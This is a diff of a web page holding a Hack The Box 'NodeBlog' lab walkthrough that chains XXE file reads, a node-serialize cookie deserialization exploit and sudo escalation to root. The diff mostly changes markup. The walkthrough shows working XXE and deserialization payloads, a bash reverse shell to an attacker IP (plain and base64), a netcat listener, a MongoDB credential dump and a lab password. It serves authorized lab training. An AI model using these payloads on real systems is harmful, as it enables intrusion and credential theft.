 <p><strong>XML External Entity (XXE)</strong> is a vulnerability where an XML parser processes attacker-controlled entity definitions. You can define an entity that references a local file, and the parser substitutes the file contents into the document.</p>
-<pre tabindex="0" aria-label="xml code or terminal block 12"><code class="language-xml" data-language="xml">&lt;?xml version="1.0"?&gt;
+<pre data-code-bar role="group" tabindex="0" aria-label="xml code, block 12"><span class="article-code-toolbar" data-language="xml"></span><code class="language-xml" data-language="xml">&lt;?xml version="1.0"?&gt;
 &lt;!DOCTYPE data [
   &lt;!ENTITY file SYSTEM "file:///etc/passwd"&gt;
 ]&gt;
@@ -126,10 +126,10 @@ a:[["children",{"s":"__PAGE__","h":160,"d":{"r":["$","$2","c",{"children":[[["$"
   &lt;markdown&gt;&amp;file;&lt;/markdown&gt;
 &lt;/post&gt;
 </code></pre>
-<p>Here, <code>&amp;file;</code> is replaced by the contents of <code>/etc/passwd</code> when the XML is parsed.</p>
+<p>Here, <code class="article-code-short">&amp;file;</code> is replaced by the contents of <code>/etc/passwd</code> when the XML is parsed.</p>
 <h3 id="step-9-read-the-server-source-code">Step 9: Read the Server Source Code</h3>
-<p>We know the app is Node.js, and common source file names are <code>server.js</code>, <code>index.js</code>, <code>app.js</code>. We target <code>/opt/blog/server.js</code> (a common deployment path on Linux).</p>
-<pre tabindex="0" aria-label="bash code or terminal block 13"><code class="language-bash" data-language="bash">cat &gt; /tmp/xxe.xml &lt;&lt; 'EOF'
+<p>We know the app is Node.js, and common source file names are <code>server.js</code>, <code class="article-code-short">index.js</code>, <code class="article-code-short">app.js</code>. We target <code>/opt/blog/server.js</code> (a common deployment path on Linux).</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 13"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat &gt; /tmp/xxe.xml &lt;&lt; 'EOF'
 &lt;?xml version="1.0"?&gt;
 &lt;!DOCTYPE data [
 &lt;!ENTITY file SYSTEM "file:///opt/blog/server.js"&gt;
@@ -145,8 +145,8 @@ curl -s -X POST http://10.129.96.160:5000/articles/xml \
   -H "Cookie: auth=REDACTED" \
   -F "file=@/tmp/xxe.xml"
 </code></pre>
-<p><strong>Result:</strong> The <code>markdown</code> textarea in the response contains the full <code>server.js</code> source. Key findings:</p>
-<pre tabindex="0" aria-label="javascript code or terminal block 14"><code class="language-javascript" data-language="javascript">const serialize = require('node-serialize')           // ← DANGER
+<p><strong>Result:</strong> The <code class="article-code-short">markdown</code> textarea in the response contains the full <code>server.js</code> source. Key findings:</p>
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 14"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">const serialize = require('node-serialize')           // ← DANGER
 const cookie_secret = "UHC-SecretCookie"              // ← leaked secret
 
 function authenticated(c) {
@@ -154,39 +154,39 @@ function authenticated(c) {
     if (c.sign == ...) { return true }
 }
 </code></pre>
-<p><strong>Why is this critical?</strong><br><code>node-serialize.unserialize()</code> is being called on the raw value of the <code>auth</code> cookie <strong>before</strong> any validation. This means whatever we put in that cookie gets deserialized. This is the vulnerability.</p>
+<p><strong>Why is this critical?</strong><br><code>node-serialize.unserialize()</code> is being called on the raw value of the <code class="article-code-short">auth</code> cookie <strong>before</strong> any validation. This means whatever we put in that cookie gets deserialized. This is the vulnerability.</p>
 <hr>
 <h2 id="phase-5-deserialization-rce-shell">Phase 5: Deserialization RCE: Shell</h2>
 <h3 id="step-10-understanding-node-serialize">Step 10: Understanding node-serialize</h3>
 <p>The <code>node-serialize</code> library has a known vulnerability: if a serialized object contains a function marked with the special prefix <code>_$$ND_FUNC$$_</code>, and that function is immediately invoked (IIFE - Immediately Invoked Function Expression), it executes arbitrary code during deserialization.</p>
 <p><strong>Normal serialized object:</strong></p>
-<pre tabindex="0" aria-label="json code or terminal block 15"><code class="language-json" data-language="json">{"user": "admin"}
+<pre data-code-bar role="group" tabindex="0" aria-label="json code, block 15"><span class="article-code-toolbar" data-language="json"></span><code class="language-json" data-language="json">{"user": "admin"}
 </code></pre>
 <p><strong>Malicious serialized object:</strong></p>
-<pre tabindex="0" aria-label="json code or terminal block 16"><code class="language-json" data-language="json">{"rce": "_$$ND_FUNC$$_function(){require('child_process').exec('id');}()"}
+<pre data-code-bar role="group" tabindex="0" aria-label="json code, block 16"><span class="article-code-toolbar" data-language="json"></span><code class="language-json" data-language="json">{"rce": "_$$ND_FUNC$$_function(){require('child_process').exec('id');}()"}
 </code></pre>
-<p>The <code>()</code> at the end of the function makes it execute immediately when unserialized.</p>
+<p>The <code class="article-code-short">()</code> at the end of the function makes it execute immediately when unserialized.</p>
 <h3 id="step-11-craft-the-reverse-shell-payload">Step 11: Craft the Reverse Shell Payload</h3>
 <p>A direct bash reverse shell has characters that break URL encoding. The safe approach is to base64-encode the shell command, then decode and execute it server-side.</p>
 <p><strong>The reverse shell command:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 17"><code class="language-bash" data-language="bash">bash -i &gt;&amp; /dev/tcp/10.10.16.84/4444 0&gt;&amp;1
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 17"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">bash -i &gt;&amp; /dev/tcp/10.10.16.84/4444 0&gt;&amp;1
 </code></pre>
 <p><strong>Base64 encoded:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 18"><code>YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNi44NC80NDQ0IDA+JjEK
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 18"><span class="article-code-toolbar" data-language="text"></span><code>YmFzaCAtaSA+JiAvZGV2L3RjcC8xMC4xMC4xNi44NC80NDQ0IDA+JjEK
 </code></pre>
 <p><strong>The deserialization payload:</strong></p>
-<pre tabindex="0" aria-label="json code or terminal block 19"><code class="language-json" data-language="json">{
+<pre data-code-bar role="group" tabindex="0" aria-label="json code, block 19"><span class="article-code-toolbar" data-language="json"></span><code class="language-json" data-language="json">{
   "rce": "_$$ND_FUNC$$_function(){require('child_process').exec('echo BASE64HERE|base64 -d|bash', function(error,stdout,stderr){console.log(stdout)});}()"
 }
 </code></pre>
 <p>This entire JSON object must be <strong>URL-encoded</strong> for the cookie (spaces, braces, quotes are all special characters in HTTP cookies).</p>
 <h3 id="step-12-start-the-listener">Step 12: Start the Listener</h3>
 <p>In a separate terminal:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 20"><code class="language-bash" data-language="bash">nc -lnvp 4444
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 20"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">nc -lnvp 4444
 </code></pre>
-<p><strong>Why netcat?</strong><br><code>nc</code> (netcat) listens on a port and prints anything that connects to it. When our reverse shell connects back, nc receives it and gives us an interactive terminal on the remote machine.</p>
+<p><strong>Why netcat?</strong><br><code class="article-code-short">nc</code> (netcat) listens on a port and prints anything that connects to it. When our reverse shell connects back, nc receives it and gives us an interactive terminal on the remote machine.</p>
 <h3 id="step-13-send-the-payload">Step 13: Send the Payload</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 21"><code class="language-bash" data-language="bash">B64=$(echo 'bash -i &gt;&amp; /dev/tcp/10.10.16.84/4444 0&gt;&amp;1' | base64 -w0)
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 21"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">B64=$(echo 'bash -i &gt;&amp; /dev/tcp/10.10.16.84/4444 0&gt;&amp;1' | base64 -w0)
 
 PAYLOAD=$(python3 -c "
 import urllib.parse, json
@@ -199,88 +199,88 @@ curl -s http://10.129.96.160:5000/ -H "Cookie: auth=${PAYLOAD}"
 </code></pre>
 <p><strong>What happens server-side:</strong>  </p>
 <ol>
-<li>Express receives the request with our malicious <code>auth</code> cookie</li>
+<li>Express receives the request with our malicious <code class="article-code-short">auth</code> cookie</li>
 <li><code>authenticated()</code> is called with our cookie value</li>
 <li><code>serialize.unserialize(cookie)</code> executes - our IIFE fires</li>
 <li><code>child_process.exec()</code> runs: decode base64 → pipe to bash → reverse shell connects out</li>
 </ol>
 <p><strong>Result:</strong> Shell received:</p>
-<pre tabindex="0" aria-label="Code or terminal block 22"><code>connect to [10.10.16.84] from (UNKNOWN) [10.129.96.160] 39852
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 22"><span class="article-code-toolbar" data-language="text"></span><code>connect to [10.10.16.84] from (UNKNOWN) [10.129.96.160] 39852
 admin@nodeblog:/opt/blog$
 </code></pre>
-<p>We have code execution as <code>admin</code>.</p>
+<p>We have code execution as <code class="article-code-short">admin</code>.</p>
 <hr>
 <h2 id="phase-6-user-flag">Phase 6: User Flag</h2>
 <h3 id="step-14-upgrade-the-shell-tty">Step 14: Upgrade the Shell (TTY)</h3>
 <p>The shell we received is a "dumb" shell - no tab completion, Ctrl+C kills it, passwords don't echo. We upgrade it.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 23"><code class="language-bash" data-language="bash">script /dev/null -c bash
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 23"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">script /dev/null -c bash
 # Press Ctrl+Z
 stty raw -echo; fg
 # Type: reset
 </code></pre>
 <p><strong>Why?</strong>  </p>
 <ul>
-<li><code>script /dev/null -c bash</code> spawns bash under a pseudo-terminal (PTY)</li>
-<li><code>Ctrl+Z</code> backgrounds it</li>
-<li><code>stty raw -echo</code> sets our local terminal to raw mode (passes all keystrokes through)</li>
-<li><code>fg</code> foregrounds the shell - now it's a proper interactive terminal</li>
+<li><code>script /dev/null <span class="whole-word">-c</span> bash</code> spawns bash under a pseudo-terminal (PTY)</li>
+<li><code class="article-code-short">Ctrl+Z</code> backgrounds it</li>
+<li><code>stty raw <span class="whole-word">-echo</span></code> sets our local terminal to raw mode (passes all keystrokes through)</li>
+<li><code class="article-code-short">fg</code> foregrounds the shell - now it's a proper interactive terminal</li>
 </ul>
 <h3 id="step-15-fix-the-home-directory">Step 15: Fix the Home Directory</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 24"><code class="language-bash" data-language="bash">chmod +x /home/admin
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 24"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">chmod +x /home/admin
 cd /home/admin
 cat user.txt
 </code></pre>
-<p><strong>Why <code>chmod +x /home/admin</code>?</strong><br>The directory <code>/home/admin</code> was deployed with permissions <code>644</code> (no execute bit). On Linux, the <strong>execute bit on a directory</strong> means "permission to enter it". Without it, even the owner can't <code>cd</code> into it or access files by path. Adding <code>+x</code> restores normal access.</p>
+<p><strong>Why <code>chmod +x /home/admin</code>?</strong><br>The directory <code>/home/admin</code> was deployed with permissions <code class="article-code-short">644</code> (no execute bit). On Linux, the <strong>execute bit on a directory</strong> means "permission to enter it". Without it, even the owner can't <code class="article-code-short">cd</code> into it or access files by path. Adding <code class="article-code-short">+x</code> restores normal access.</p>
 <p><strong>This is a misconfiguration bug specific to this machine's deployment.</strong> Real-world lesson: directory permissions matter just as much as file permissions.</p>
 <p><strong>Flag:</strong> <code>61e24c[redacted]3b3b3a4c92</code></p>
 <hr>
 <h2 id="phase-7-privilege-escalation-to-root">Phase 7: Privilege Escalation to Root</h2>
 <h3 id="step-16-enumerate-running-services">Step 16: Enumerate Running Services</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 25"><code class="language-bash" data-language="bash">netstat -tnlp
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 25"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">netstat -tnlp
 </code></pre>
 <p>Output shows <code>127.0.0.1:27017</code> - that's <strong>MongoDB</strong>, listening only on localhost. It's accessible from our shell.</p>
 <p> Any internal service is worth probing. Databases often hold credentials. No authentication was required here.</p>
 <h3 id="step-17-dump-mongodb-credentials">Step 17: Dump MongoDB Credentials</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 26"><code class="language-bash" data-language="bash">mongo blog --eval "db.users.find().forEach(printjson)"
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 26"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">mongo blog --eval "db.users.find().forEach(printjson)"
 </code></pre>
 <p><strong>Breaking it down:</strong></p>
 <ul>
-<li><code>mongo blog</code> : connect to the <code>blog</code> database</li>
-<li><code>--eval "..."</code> : run a JavaScript expression non-interactively</li>
-<li><code>db.users.find().forEach(printjson)</code> : dump all documents in the <code>users</code> collection, pretty-printed</li>
+<li><code>mongo blog</code>: connect to the <code class="article-code-short">blog</code> database</li>
+<li><code><span class="whole-word">--eval</span> "..."</code>: run a JavaScript expression non-interactively</li>
+<li><code>db.users.find().forEach(printjson)</code>: dump all documents in the <code class="article-code-short">users</code> collection, pretty-printed</li>
 </ul>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="json code or terminal block 27"><code class="language-json" data-language="json">{
+<pre data-code-bar role="group" tabindex="0" aria-label="json code, block 27"><span class="article-code-toolbar" data-language="json"></span><code class="language-json" data-language="json">{
   "username": "admin",
   "password": "REDACTED"
 }
 </code></pre>
 <p>Plaintext password. Developers often store passwords in plain text in development databases and forget to hash them before deploying.</p>
 <h3 id="step-18-check-sudo-permissions">Step 18: Check sudo Permissions</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 28"><code class="language-bash" data-language="bash">sudo -l
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 28"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo -l
 </code></pre>
 <p>Enter <code>IppsecSaysPleaseSubscribe</code> when prompted.</p>
 <p>Output:</p>
-<pre tabindex="0" aria-label="Code or terminal block 29"><code>User admin may run the following commands on nodeblog:
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 29"><span class="article-code-toolbar" data-language="text"></span><code>User admin may run the following commands on nodeblog:
     (ALL) ALL
     (ALL : ALL) ALL
 </code></pre>
 <p><strong>Admin can run ANY command as ANY user.</strong> This is the highest possible sudo privilege - equivalent to being root already.</p>
-<p><strong>Why does <code>su -</code> fail but <code>sudo su</code> works?</strong>  </p>
+<p><strong>Why does <code class="article-code-short">su -</code> fail but <code class="article-code-short">sudo su</code> works?</strong>  </p>
 <ul>
-<li><code>su -</code> switches to root using <strong>root's password</strong> (unknown to us)</li>
-<li><code>sudo su</code> runs <code>su</code> <strong>as root</strong> (using admin's password, which we know)</li>
+<li><code class="article-code-short">su -</code> switches to root using <strong>root's password</strong> (unknown to us)</li>
+<li><code class="article-code-short">sudo su</code> runs <code class="article-code-short">su</code> <strong>as root</strong> (using admin's password, which we know)</li>
 </ul>
 <h3 id="step-19-get-root">Step 19: Get Root</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 30"><code class="language-bash" data-language="bash">sudo su
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 30"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo su
 </code></pre>
 <p>Enter <code>IppsecSaysPleaseSubscribe</code>.</p>
-<pre tabindex="0" aria-label="bash code or terminal block 31"><code class="language-bash" data-language="bash">cat /root/root.txt
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 31"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /root/root.txt
 </code></pre>
 <p><strong>Flag:</strong> <code>fc9b3e1[redacted]5dab9d86</code></p>
 <hr>
 <h2 id="full-attack-chain-summary">Full Attack Chain Summary</h2>
-<pre tabindex="0" aria-label="Code or terminal block 32"><code>[Port Scan] 
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 32"><span class="article-code-toolbar" data-language="text"></span><code>[Port Scan] 
     → port 5000: Node.js/Express Blog
     
 [NoSQL Injection] 
@@ -334,7 +334,7 @@ cat user.txt
 </tr>
 <tr>
 <td>Deserialization RCE</td>
-<td><code>unserialize()</code> Called on untrusted user input (cookie)</td>
+<td><code class="article-code-short">unserialize()</code> called on untrusted user input (cookie)</td>
 <td>Do not deserialize data from untrusted sources</td>
 </tr>
 <tr>
@@ -344,29 +344,26 @@ cat user.txt
 </tr>
 <tr>
 <td>Overpowered sudo</td>
-<td><code>(ALL) ALL</code> Sudo rule</td>
+<td><code class="article-code-short">(ALL) ALL</code> sudo rule</td>
 <td>Follow principle of least privilege</td>
 </tr>
 </tbody></table>
 <hr>
-<p><em>Pwned by: 10.10.16.84 | Machine IP: 10.129.96.160 | Date: 2026-06-10</em></p>14:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L2a",null,{"headings":[{"id":"phase-1-reconnaissance","label":"Phase 1: Reconnaissance"},{"id":"phase-2-web-application-enumeration","label":"Phase 2: Web Application Enumeration"},{"id":"phase-3-nosql-injection-authentication-bypass","label":"Phase 3: NoSQL Injection: Authentication Bypass"},{"id":"phase-4-xxe-file-read","label":"Phase 4: XXE: File Read"},{"id":"phase-5-deserialization-rce-shell","label":"Phase 5: Deserialization RCE: Shell"},{"id":"phase-6-user-flag","label":"Phase 6: User Flag"},{"id":"phase-7-privilege-escalation-to-root","label":"Phase 7: Privilege Escalation to Root"},{"id":"full-attack-chain-summary","label":"Full Attack Chain Summary"},{"id":"key-lessons","label":"Key Lessons"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/3c8d275b9b54e1d0499a7314971aeb72d06f4929/HTB-NodeBlog.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit 3c8d275b9b54",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"7 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$2b"}}]]}]
-15:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-16:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$Ld","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$Ld","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$Ld","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$Ld","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
-2c:T561,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/#article","headline":"Hack The Box: NodeBlog Walkthrough","description":"A MongoDB query-object login bypass led to XXE source disclosure and node-serialize cookie RCE, after which a plaintext database password gave the admin account unrestricted sudo access.","url":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/","datePublished":"2026-06-11T12:32:24.000Z","dateModified":"2026-06-11T12:32:24.000Z","wordCount":1715,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/3c8d275b9b54e1d0499a7314971aeb72d06f4929/HTB-NodeBlog.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-nodeblog-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: NodeBlog Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-nodeblog-walkthrough/"}]}]}17:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$2c"}}]
-18:["$","link","0",{"rel":"stylesheet","href":"/_next/static/css/e41a53810bf6bdce.css","precedence":"next"}]
-19:["$","$L2d",null,{"children":["$","$1f",null,{"name":"Next.MetadataOutlet","children":"$@2e"}]}]
-20:["$","link","35",{"rel":"icon","href":"/favicon.ico","type":"image/x-icon","sizes":"32x32"}]
-21:["$","link","36",{"rel":"icon","href":"/icon.svg","type":"image/svg+xml"}]
-22:["$","link","37",{"rel":"icon","href":"/icon-192.png","type":"image/png","sizes":"192x192"}]
-23:["$","link","38",{"rel":"icon","href":"/icon-512.png","type":"image/png","sizes":"512x512"}]
-24:["$","link","39",{"rel":"apple-touch-icon","href":"/apple-touch-icon.png","sizes":"180x180"}]
-25:["$","$L2f","40",{}]
-28:true
+<p><em>Pwned by: 10.10.16.84 | Machine IP: 10.129.96.160 | Date: 2026-06-10</em></p>13:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L25",null,{"children":["$","$L27",null,{"headings":[{"id":"phase-1-reconnaissance","label":"Phase 1: Reconnaissance"},{"id":"phase-2-web-application-enumeration","label":"Phase 2: Web Application Enumeration"},{"id":"phase-3-nosql-injection-authentication-bypass","label":"Phase 3: NoSQL Injection: Authentication Bypass"},{"id":"phase-4-xxe-file-read","label":"Phase 4: XXE: File Read"},{"id":"phase-5-deserialization-rce-shell","label":"Phase 5: Deserialization RCE: Shell"},{"id":"phase-6-user-flag","label":"Phase 6: User Flag"},{"id":"phase-7-privilege-escalation-to-root","label":"Phase 7: Privilege Escalation to Root"},{"id":"full-attack-chain-summary","label":"Full Attack Chain Summary"},{"id":"key-lessons","label":"Key Lessons"}]}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/3c8d275b9b54e1d0499a7314971aeb72d06f4929/HTB-NodeBlog.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":[["CyberKareem",[["$","$2","0",{"children":["/",["$","wbr",null,{}],"OSWE-Prep"]}]]],", commit 3c8d275b9b54",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"7 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$28"}}]]}]
+14:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-finder",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":["Retired Hack The Box walkthroughs",[]]}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-laboratory-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-laboratory-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Laboratory Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-routerspace-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-routerspace-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: RouterSpace Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start 